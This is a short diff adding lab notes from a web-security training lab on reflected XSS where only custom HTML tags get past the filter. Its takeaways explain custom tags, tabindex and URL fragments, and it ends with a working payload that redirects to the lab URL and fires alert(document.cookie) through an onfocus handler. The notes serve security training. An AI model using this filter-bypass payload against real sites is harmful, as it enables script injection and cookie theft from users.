@@ -1,0 +1,16 @@
+<!-- Reflected XSS into HTML context with all tags blocked except custom ones -->
+
+<!-- 
+    Takeaways from the lab: 
+1. When  normal tags are blocked, we can make use of custom tags.
+2. We can make a non-focusable element focusable using tabindex attribute.
+3. We can use #id-of-element in the url to jump to that specific element on the page.
+-->
+
+<!-- final payload -->
+<script>
+ document.location = 'https://0a8400360356302780f3a8e1001300e7.web-security-academy.net/?search=%3Cmy-book+onfocus%3D%27alert%28document.cookie%29%27++tabindex%3D%221%22+id%3D%27xyz%27%3E%3C%2Fmy-book%3E#xyz'
+</script>
+
+
+
